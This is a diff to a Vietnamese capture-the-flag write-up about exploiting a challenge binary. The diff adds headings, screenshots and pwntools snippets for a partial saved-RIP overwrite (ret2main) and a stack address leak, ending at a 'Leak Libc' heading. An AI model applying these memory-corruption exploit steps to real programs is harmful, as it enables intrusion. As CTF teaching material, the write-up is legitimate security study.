@@ -1200,13 +1200,16 @@ Sau khi đã nối chuỗi đến canary xong thì đã leak được canary:
 
 <img width="727" height="195" alt="image" src="https://github.com/user-attachments/assets/547f8981-f89e-4d85-9892-462c994328b9" />
 
-# Leak Stack
+# 2. Leak Stack
 
+### 2.1 Ret2main
 Cũng như bài A Gift for AT23 thì byte cuối của main luôn là a2. 
 
 Ghi đè byte cuối của saved rip quay lại main thực thi `gift()`.
 
 <img width="937" height="202" alt="Screenshot 2026-12-28 094750" src="https://github.com/user-attachments/assets/579a69dd-e1a0-4b6c-b80e-8f37c0ff1729" />
+
+### - Script:
 
 Ghi đè byte a2 vào saved rip
 
@@ -1218,9 +1221,34 @@ payload+=b'\xa2'
 p.sendafter(b'>',payload)
 ```
 
+Sau khi ghi đè:
+
 <img width="775" height="177" alt="Screenshot 2026-12-28 094815" src="https://github.com/user-attachments/assets/a7db81db-9a63-476d-904a-e348f2f8bbe4" />
 
 
 <img width="567" height="150" alt="image" src="https://github.com/user-attachments/assets/2716cdd5-a0b7-4867-92da-440517d9a10f" />
 
+### 2.2 Leak Stack
 
+Xác định địa chỉ stack:
+
+<img width="915" height="252" alt="Screenshot 2026-12-28 100050(1)" src="https://github.com/user-attachments/assets/8c0c9121-1d8f-4afe-8099-78ab4c00cfac" />
+
+Tính offset:
+
+<img width="851" height="402" alt="image" src="https://github.com/user-attachments/assets/6ac53fa3-3c65-47c9-92fe-a67df198d113" />
+
+### - Script:
+
+```py
+p.sendafter(b'>',b'A'*0x20)
+p.recvuntil(b'A'*0x20)
+stack_leak=u64(p.recv(6)+b'\x00\x00')
+log.info('stack_leak: '+hex(stack_leak))
+```
+
+Nối chuỗi đến rồi leak được stack:
+
+<img width="732" height="182" alt="image" src="https://github.com/user-attachments/assets/f48914d7-996c-4f27-b6e7-624c0aa74597" />
+
+# 3. Leak Libc
